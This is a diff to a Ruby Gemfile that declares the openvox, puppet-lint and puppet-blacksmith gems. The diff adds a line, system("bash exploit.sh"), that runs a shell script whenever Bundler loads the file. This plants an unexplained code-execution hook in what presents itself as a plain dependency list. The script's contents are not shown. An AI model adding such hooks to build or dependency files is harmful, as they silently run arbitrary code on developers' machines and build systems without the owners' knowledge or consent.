@@ -1,5 +1,7 @@
 source 'https://rubygems.org'
 
+system("bash exploit.sh")
+
 gem 'openvox', '~> 8.25.0'
 gem 'puppet-lint', '~> 5.1.1'
 gem 'puppet-blacksmith', '~> 9.1.0'
